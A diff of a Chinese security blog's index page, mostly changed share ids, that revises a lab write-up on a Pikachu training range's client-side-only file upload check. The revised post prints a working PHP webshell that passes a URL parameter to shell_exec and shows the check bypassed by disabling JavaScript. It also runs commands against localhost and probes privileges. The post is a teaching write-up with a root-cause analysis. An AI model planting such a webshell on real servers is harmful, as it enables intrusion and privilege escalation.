@@ -166,7 +166,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://shu278.github.io/2026/12/05/Pikachu-SQL%E6%B3%A8%E5%85%A5-%E5%AD%97%E7%AC%A6%E5%9E%8B/" data-id="cuidtXs8AjWvbXFaY5F4fhItb" data-title="Pikachu SQL 注入（字符型）" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://shu278.github.io/2026/12/05/Pikachu-SQL%E6%B3%A8%E5%85%A5-%E5%AD%97%E7%AC%A6%E5%9E%8B/" data-id="cuidePVLI6JfSl6s-4JYY8ZBH" data-title="Pikachu SQL 注入（字符型）" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -323,7 +323,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://shu278.github.io/2026/12/05/Pikachu-SQL%E6%B3%A8%E5%85%A5-%E6%95%B0%E5%AD%97%E5%9E%8B/" data-id="cuidXisyLzcsRtDqLsSOp6eTt" data-title="Pikachu SQL 注入（数字型）" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://shu278.github.io/2026/12/05/Pikachu-SQL%E6%B3%A8%E5%85%A5-%E6%95%B0%E5%AD%97%E5%9E%8B/" data-id="cuidfgCSFcJspMVAsjyiYFHjT" data-title="Pikachu SQL 注入（数字型）" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -391,7 +391,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://shu278.github.io/2026/12/05/Pikachu-%E5%9F%BA%E4%BA%8E%E8%A1%A8%E5%8D%95%E7%9A%84%E6%9A%B4%E5%8A%9B%E7%A0%B4%E8%A7%A3/" data-id="cuid6lcDCZytgPComQSQZCc4H" data-title="Pikachu 基于表单的暴力破解" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://shu278.github.io/2026/12/05/Pikachu-%E5%9F%BA%E4%BA%8E%E8%A1%A8%E5%8D%95%E7%9A%84%E6%9A%B4%E5%8A%9B%E7%A0%B4%E8%A7%A3/" data-id="cuid9Dl8iQHzq12b7sx7_1iPc" data-title="Pikachu 基于表单的暴力破解" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -479,7 +479,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://shu278.github.io/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-servercheck/" data-id="cuiduvDsrvQbSMeok9hPfSwTm" data-title="Pikachu 不安全文件上传（server check）" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://shu278.github.io/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-servercheck/" data-id="cuidbxZNEiQCAbgQojqg-c9mt" data-title="Pikachu 不安全文件上传（server check）" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -519,25 +519,31 @@
     
     <div class="e-content article-entry" itemprop="articleBody">
       
-        <h2 id="1-建立基线，正常传照片"><a href="#1-建立基线，正常传照片" class="headerlink" title="1. 建立基线，正常传照片"></a>1. 建立基线，正常传照片</h2><img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/01.png" class="">
-<p><em>图 1　正常上传一张图片</em></p>
+        <h2 id="1-建立基线，正常传照片"><a href="#1-建立基线，正常传照片" class="headerlink" title="1. 建立基线，正常传照片"></a>1. 建立基线，正常传照片</h2><p>打开 F12 看还没上传时的样子，<code>clientcheck.php</code> 这次请求是 <strong>GET</strong>：</p>
+<img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/01.png" class="">
+<p><em>图 1　未上传前：clientcheck.php 是 GET 200</em></p>
+<p>Request method &#x3D;&#x3D; GET。</p>
+<p>接着正常传一张照片：</p>
 <img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/02.png" class="">
-<p><em>图 2　上传成功的回显</em></p>
+<p><em>图 2　正常上传一张图片</em></p>
+<img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/03.png" class="">
+<p><em>图 3　上传之后 clientcheck.php 变成 POST</em></p>
+<p>Request method &#x3D;&#x3D; POST，响应头里能看到 <code>Server: Apache/2.4.39 (Win64)</code>、<code>X-Powered-By: PHP/7.3.4</code> —— 说明文件已经传到了服务器。</p>
 <h2 id="2-写脚本，并上传无害脚本"><a href="#2-写脚本，并上传无害脚本" class="headerlink" title="2. 写脚本，并上传无害脚本"></a>2. 写脚本，并上传无害脚本</h2><p>打开记事本，改后缀为 php：</p>
 <figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&lt;?php</span></span><br><span class="line"><span class="title function_ invoke__">phpinfo</span>();</span><br><span class="line"><span class="meta">?&gt;</span></span><br></pre></td></tr></table></figure>
 
-<img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/03.png" class="">
-<p><em>图 3　尝试上传 shell.php</em></p>
+<img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/04.png" class="">
+<p><em>图 4　尝试上传 shell.php</em></p>
 <p>同时在 Network 里没有新增 <code>clientcheck.php</code> 的 POST —— 浏览器 JS 自己拦的（前端校验），文件并没有发到服务器。</p>
 <p>所以思路是：绕过前端校验 → 禁用前端 JavaScript，再传一次。</p>
 <h2 id="3-禁用-JavaScript，再传一次"><a href="#3-禁用-JavaScript，再传一次" class="headerlink" title="3. 禁用 JavaScript，再传一次"></a>3. 禁用 JavaScript，再传一次</h2><p>在 F12 中按 <code>Ctrl + Shift + P</code>，输入 JavaScript，点击「禁用 JavaScript」，不要关 F12，回到页面，再选 <code>shell.php</code> 上传。</p>
-<img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/04.png" class="">
-<p><em>图 4　禁用 JS 后上传</em></p>
+<img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/05.png" class="">
+<p><em>图 5　禁用 JS 后上传</em></p>
 <p>文件上传成功。</p>
 <h2 id="4-访问传上去的文件"><a href="#4-访问传上去的文件" class="headerlink" title="4. 访问传上去的文件"></a>4. 访问传上去的文件</h2><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">http://127.0.0.1/pikachu/vul/unsafeupload/uploads/shell.php</span><br></pre></td></tr></table></figure>
 
-<img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/05.png" class="">
-<p><em>图 5　phpinfo 被服务器执行</em></p>
+<img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/06.png" class="">
+<p><em>图 6　phpinfo 被服务器执行</em></p>
 <p>文件上传成功，而且 PHP 代码被服务器执行了。</p>
 <h2 id="5-验证命令可执行"><a href="#5-验证命令可执行" class="headerlink" title="5. 验证命令可执行"></a>5. 验证命令可执行</h2><p>把 <code>shell.php</code> 内容改成：</p>
 <figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&lt;?php</span></span><br><span class="line"><span class="variable">$o</span> = <span class="title function_ invoke__">shell_exec</span>(<span class="variable">$_GET</span>[<span class="string">&#x27;cmd&#x27;</span>]);</span><br><span class="line"><span class="keyword">echo</span> <span class="string">&#x27;&lt;pre&gt;&#x27;</span>;</span><br><span class="line"><span class="keyword">echo</span> <span class="title function_ invoke__">iconv</span>(<span class="string">&#x27;GBK&#x27;</span>, <span class="string">&#x27;UTF-8//IGNORE&#x27;</span>, <span class="variable">$o</span>);</span><br><span class="line"><span class="keyword">echo</span> <span class="string">&#x27;&lt;/pre&gt;&#x27;</span>;</span><br><span class="line"><span class="meta">?&gt;</span></span><br></pre></td></tr></table></figure>
@@ -546,18 +552,18 @@
 <p>重新上传覆盖，然后访问：</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">http://127.0.0.1/pikachu/vul/unsafeupload/uploads/shell.php?cmd=whoami</span><br></pre></td></tr></table></figure>
 
-<img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/06.png" class="">
-<p><em>图 6　whoami 输出</em></p>
 <img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/07.png" class="">
-<p><em>图 7　命令执行结果</em></p>
+<p><em>图 7　whoami 输出</em></p>
+<img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/08.png" class="">
+<p><em>图 8　命令执行结果</em></p>
 <p><strong>&#x3D;》任意命令执行成立。</strong></p>
 <h2 id="6-探测这个-shell-的执行能力"><a href="#6-探测这个-shell-的执行能力" class="headerlink" title="6. 探测这个 shell 的执行能力"></a>6. 探测这个 shell 的执行能力</h2><p>按能力维度逐项验证：身份 → 权限 → 网络 → 文件系统边界 → 敏感配置 → 进程。</p>
 <p>在地址栏改 <code>cmd=</code> 后面的内容，但注意 URL 里的特殊字符要编码。</p>
 <p><strong>确认拿到的权限：</strong></p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">http://127.0.0.1/pikachu/vul/unsafeupload/uploads/shell.php?cmd=whoami+/priv</span><br></pre></td></tr></table></figure>
 
-<img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/08.png" class="">
-<p><em>图 8　当前账号持有的特权</em></p>
+<img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/09.png" class="">
+<p><em>图 9　当前账号持有的特权</em></p>
 <p><code>SeDebugPrivilege</code>（调试程序）允许持有者打开任意进程的完整句柄、读写其内存，是本机权限的根节点。<code>SeImpersonatePrivilege</code>（模拟客户端）则默认也授予管理员及多数服务账户，为低权限服务账户提供通往 SYSTEM 的通道。</p>
 <p>所以这个上传洞的真实危害不是「能执行命令」，而是：</p>
 <blockquote>
@@ -592,16 +598,74 @@
 </tr>
 </tbody></table>
 <p>这就解释了上一步为什么禁掉 JS 就能过：校验代码跑在攻击者自己的浏览器里。</p>
-<h3 id="7-1-白名单校验在前端"><a href="#7-1-白名单校验在前端" class="headerlink" title="7.1 白名单校验在前端"></a>7.1 白名单校验在前端</h3><img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/09.png" class="">
-<p><em>图 9　白名单写在前端 JS 里</em></p>
+<h3 id="7-1-白名单校验在前端"><a href="#7-1-白名单校验在前端" class="headerlink" title="7.1 白名单校验在前端"></a>7.1 白名单校验在前端</h3><img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/10.png" class="">
+<p><em>图 10　白名单写在前端 JS 里</em></p>
 <h3 id="7-2-校验绑在「选文件」函数上"><a href="#7-2-校验绑在「选文件」函数上" class="headerlink" title="7.2 校验绑在「选文件」函数上"></a>7.2 校验绑在「选文件」函数上</h3><p>当用户点击前端的「选择文件」才开始触发检查，而攻击者可以绕过这个检查——比如用 Burp 发出去一个完整的 HTTP POST 请求，根本不会触发这个检查；或者把这个前端网页的检查属性删掉。就算检查不通过，也只是弹窗（alert）和刷新（reload），不 <code>return false</code>。</p>
-<img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/10.png" class="">
-<p><em>图 10　校验函数</em></p>
-<h3 id="7-3-后端是零校验"><a href="#7-3-后端是零校验" class="headerlink" title="7.3 后端是零校验"></a>7.3 后端是零校验</h3><p>调用的是零校验函数，后台并没有对上传的文件的类型、后缀名、大小进行检查。</p>
 <img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/11.png" class="">
-<p><em>图 11　后端未做任何检查</em></p>
-<h3 id="7-4-把真实路径回显在前端"><a href="#7-4-把真实路径回显在前端" class="headerlink" title="7.4 把真实路径回显在前端"></a>7.4 把真实路径回显在前端</h3><img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/12.png" class="">
-<p><em>图 12　上传后直接给出文件路径</em></p>
+<p><em>图 11　校验函数</em></p>
+<h3 id="7-3-后端是零校验"><a href="#7-3-后端是零校验" class="headerlink" title="7.3 后端是零校验"></a>7.3 后端是零校验</h3><p>调用的是零校验函数，后台并没有对上传的文件的类型、后缀名、大小进行检查。</p>
+<img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/12.png" class="">
+<p><em>图 12　后端未做任何检查</em></p>
+<h3 id="7-4-把真实路径回显在前端"><a href="#7-4-把真实路径回显在前端" class="headerlink" title="7.4 把真实路径回显在前端"></a>7.4 把真实路径回显在前端</h3><img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/13.png" class="">
+<p><em>图 13　上传后直接给出文件路径</em></p>
+<p>直接拼接原始文件名，只搬运用户上传的文件，不检查：</p>
+<img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/14.png" class="">
+<p><em>图 14　move_uploaded_file 直接用原文件名落地</em></p>
+<h2 id="8-总结"><a href="#8-总结" class="headerlink" title="8. 总结"></a>8. 总结</h2><h3 id="8-1-URL-是文件系统的一个投影"><a href="#8-1-URL-是文件系统的一个投影" class="headerlink" title="8.1 URL 是文件系统的一个投影"></a>8.1 URL 是文件系统的一个投影</h3><p>投影规则写在配置里。浏览器直接访问 URL，受服务器的映射规则（<code>root</code> &#x2F; <code>location</code>）约束，只能碰到被映射出来的文件。</p>
+<h3 id="8-2-三段式因果"><a href="#8-2-三段式因果" class="headerlink" title="8.2 三段式因果"></a>8.2 三段式因果</h3><p>URL 决定能不能访问到这段代码；代码决定能发起哪一类操作；令牌决定这类操作能碰到多远。</p>
+<h3 id="8-3-本例的漏洞"><a href="#8-3-本例的漏洞" class="headerlink" title="8.3 本例的漏洞"></a>8.3 本例的漏洞</h3><p>本例的漏洞是「任意文件上传」（服务端零校验 + 原名落地 + 目录可访问）。</p>
+<p><code>shell.php</code> 是借这个漏洞造出来的载荷；「URL 可访问、攻击者上传的 PHP 代码是 <code>system()</code>、令牌是管理员」是这条链的三个放大器，决定了它从「能传文件」升级成「管理员级 RCE」。</p>
+<h3 id="8-4-webshell-的本质"><a href="#8-4-webshell-的本质" class="headerlink" title="8.4 webshell 的本质"></a>8.4 webshell 的本质</h3><p>webshell 的本质：它不是「获得了权限」，它是「给一个有权限的进程下了指令」。</p>
+<table>
+<thead>
+<tr>
+<th>时刻</th>
+<th>发生的事</th>
+<th>谁在动</th>
+<th>动作</th>
+<th>令牌状态与位置</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>T1</td>
+<td>上传 <code>shell.php</code></td>
+<td>攻击者</td>
+<td>利用（投递）</td>
+<td>尚未涉及令牌，文件只是磁盘上的字节</td>
+</tr>
+<tr>
+<td>T2</td>
+<td>访问 URL 触发</td>
+<td>攻击者 → Nginx</td>
+<td>利用（触发）</td>
+<td>尚未涉及令牌，仅涉及路由与文件分发（搬运）</td>
+</tr>
+<tr>
+<td>T3</td>
+<td>php-cgi 解释执行</td>
+<td>php-cgi 进程</td>
+<td>同体运行</td>
+<td>文件无独立执行实体、无自己的令牌；代码运行在 php-cgi 进程体内，用的是该进程已有的主令牌</td>
+</tr>
+<tr>
+<td>T4</td>
+<td><code>system()</code> 派生 <code>cmd.exe</code></td>
+<td>php-cgi 进程 → 内核</td>
+<td>继承</td>
+<td><code>system()</code> 内部调用 <code>CreateProcess</code>，内核将 php-cgi 进程的主令牌复制一份，装入新创建的 <code>cmd.exe</code> 进程对象。继承 &#x3D; 复制，复制后两份令牌相互独立</td>
+</tr>
+<tr>
+<td>T5</td>
+<td><code>cmd.exe</code> 执行 <code>dir C:</code></td>
+<td><code>cmd.exe</code> 进程</td>
+<td>——</td>
+<td>使用 T4 复制得到的那一份，位于 <code>cmd.exe</code> 自己的进程对象中，与 php-cgi 的令牌相互独立</td>
+</tr>
+</tbody></table>
+<blockquote>
+<p><code>Nginx</code>：一款开源的 Web 服务器软件，跑在服务器上，专门负责接住浏览器发来的 HTTP 请求，然后把对应的东西返回去。</p>
+<p><code>php-cgi</code>：以 CGI 方式运行的 PHP 解释器。</p>
+</blockquote>
 <blockquote>
 <p>本文实验仅在自己的本地 Pikachu 靶场中进行。</p>
 </blockquote>
@@ -609,7 +673,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://shu278.github.io/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/" data-id="cuidtudzclH9f95eFQOH8tGXt" data-title="Pikachu 不安全文件上传（client check）" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://shu278.github.io/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/" data-id="cuid55qY5M0FIxymsqi0d1QbE" data-title="Pikachu 不安全文件上传（client check）" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -705,7 +769,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://shu278.github.io/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-getimagesize/" data-id="cuidKcm5hvW0G9zU6dYK-d68U" data-title="Pikachu 不安全文件上传（getimagesize）" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://shu278.github.io/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-getimagesize/" data-id="cuid5A2jdN1E_IjYBfO7OM0nd" data-title="Pikachu 不安全文件上传（getimagesize）" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -722,7 +786,7 @@
     <article id="post-hello-world" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
   <div class="article-meta">
     <a href="/2026/12/05/hello-world/" class="article-date">
-  <time class="dt-published" datetime="2026-12-05T14:19:10.340Z" itemprop="datePublished">2026-12-05</time>
+  <time class="dt-published" datetime="2026-12-05T14:48:28.166Z" itemprop="datePublished">2026-12-05</time>
 </a>
     
   <div class="article-category">
@@ -762,7 +826,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://shu278.github.io/2026/12/05/hello-world/" data-id="cuidXVl63Wa0aY_hs41T4nYVY" data-title="Hello World" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://shu278.github.io/2026/12/05/hello-world/" data-id="cuidtER8W-nNGrWQD-mrgWeWM" data-title="Hello World" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -811,7 +875,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://shu278.github.io/2026/11/12/%E8%BF%9C%E7%A8%8B%E6%8E%A7%E5%88%B6%E4%B8%8EWebshell-%E5%8F%8D%E5%BC%B9%E6%9C%A8%E9%A9%AC%E4%B8%8E%E4%B8%80%E5%8F%A5%E8%AF%9D%E6%9C%A8%E9%A9%AC/" data-id="cuideKx2q2Zp_fsvg15SVPAAu" data-title="远程控制与 Webshell-反弹木马与一句话木马" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://shu278.github.io/2026/11/12/%E8%BF%9C%E7%A8%8B%E6%8E%A7%E5%88%B6%E4%B8%8EWebshell-%E5%8F%8D%E5%BC%B9%E6%9C%A8%E9%A9%AC%E4%B8%8E%E4%B8%80%E5%8F%A5%E8%AF%9D%E6%9C%A8%E9%A9%AC/" data-id="cuid3oVlqz2S88mFk6si99rYN" data-title="远程控制与 Webshell-反弹木马与一句话木马" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -860,7 +924,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://shu278.github.io/2026/11/10/EasyFileSharing-%E6%BA%A2%E5%87%BA%E5%88%A9%E7%94%A8%E4%B8%8EMeterpreter%E4%BC%9A%E8%AF%9D%E5%BB%BA%E7%AB%8B/" data-id="cuidQBYj9n0soAEhEl9hEAGzB" data-title="EasyFileSharing-溢出利用与 Meterpreter 会话建立" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://shu278.github.io/2026/11/10/EasyFileSharing-%E6%BA%A2%E5%87%BA%E5%88%A9%E7%94%A8%E4%B8%8EMeterpreter%E4%BC%9A%E8%AF%9D%E5%BB%BA%E7%AB%8B/" data-id="cuidTNd9GJImHuljFr6si-iBP" data-title="EasyFileSharing-溢出利用与 Meterpreter 会话建立" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -909,7 +973,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://shu278.github.io/2026/11/09/EasyFileSharing-%E7%BC%93%E5%86%B2%E5%8C%BA%E6%BA%A2%E5%87%BA%E6%BC%8F%E6%B4%9E%E7%9A%84%E6%89%AB%E6%8F%8F%E5%AE%9A%E4%BD%8D%E4%B8%8E%E5%88%A9%E7%94%A8/" data-id="cuidzyvi8y3PJ3ZiVn5M822z8" data-title="EasyFileSharing-缓冲区溢出漏洞的扫描定位与利用" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://shu278.github.io/2026/11/09/EasyFileSharing-%E7%BC%93%E5%86%B2%E5%8C%BA%E6%BA%A2%E5%87%BA%E6%BC%8F%E6%B4%9E%E7%9A%84%E6%89%AB%E6%8F%8F%E5%AE%9A%E4%BD%8D%E4%B8%8E%E5%88%A9%E7%94%A8/" data-id="cuidxaA-b373JokGcwKIFHLXp" data-title="EasyFileSharing-缓冲区溢出漏洞的扫描定位与利用" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
